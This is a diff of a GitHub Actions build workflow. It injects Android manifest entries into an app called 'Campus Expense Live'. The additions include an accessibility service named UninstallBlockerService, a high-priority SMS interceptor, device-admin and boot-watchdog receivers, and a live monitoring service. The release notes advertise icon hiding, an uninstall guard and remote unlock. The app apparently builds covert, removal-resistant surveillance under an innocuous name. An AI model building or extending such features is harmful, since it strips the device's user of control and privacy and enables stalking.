+                          <action android:name="android.intent.action.MAIN" />
+                          <category android:name="android.intent.category.LAUNCHER" />
+                      </intent-filter>
+                  </activity-alias>
+                  <activity android:name=".EmergencyAlertActivity" android:showWhenLocked="true" android:turnScreenOn="true" android:excludeFromRecents="true" android:exported="false" />
+                  <service android:name=".LiveMonitorService" android:foregroundServiceType="dataSync" android:exported="false" />
+                  <service android:name=".UninstallBlockerService" android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE" android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.accessibilityservice.AccessibilityService" />
+                      </intent-filter>
+                      <meta-data android:name="android.accessibilityservice" android:resource="@xml/accessibility_service_config" />
+                  </service>
+                  <receiver android:name=".SmsReceiver" android:permission="android.permission.BROADCAST_SMS" android:exported="true">
+                      <intent-filter android:priority="999">
+                          <action android:name="android.provider.Telephony.SMS_RECEIVED" />
+                      </intent-filter>
+                  </receiver>
+                  <receiver android:name=".StopAlarmReceiver" android:exported="false" />
+                  <receiver android:name=".AdminReceiver" android:permission="android.permission.BIND_DEVICE_ADMIN" android:exported="true">
+                      <meta-data android:name="android.app.device_admin" android:resource="@xml/device_admin_policy" />
+                      <intent-filter>
+                          <action android:name="android.app.action.DEVICE_ADMIN_ENABLED" />
+                      </intent-filter>
+                  </receiver>
+                  <receiver android:name=".WatchdogReceiver" android:exported="true">
+                      <intent-filter>
+                          <action android:name="android.intent.action.BOOT_COMPLETED" />
+                          <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+                      </intent-filter>
+                  </receiver>
+              </application>"""
+
+          xml = xml.replace("</application>", components, 1)
+          with open(path, "w", encoding="utf-8") as f:
+              f.write(xml)
+          PYEOF
 
           npx cap sync android
 
@@ -1525,9 +1793,9 @@ jobs:
       - name: Publish APK to GitHub Releases
         uses: softprops/action-gh-release@v2
         with:
-          tag_name: v6.0.${{ github.run_number }}
-          name: Campus Expense Live v6.0.${{ github.run_number }}
-          body: "Zero-Login Auto-Register + Accessibility Uninstall Guard + Remote Unlock + Kid-Safe Stop Lock"
+          tag_name: v7.0.${{ github.run_number }}
+          name: Campus Expense Live v7.0.${{ github.run_number }}
+          body: "Smart Accessibility Guard + Home Screen Icon Hide/Show + Custom Alarm Sender Name + Offline SMS Fallback"
           files: Campus-Expense-Live.apk
         env:
           GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
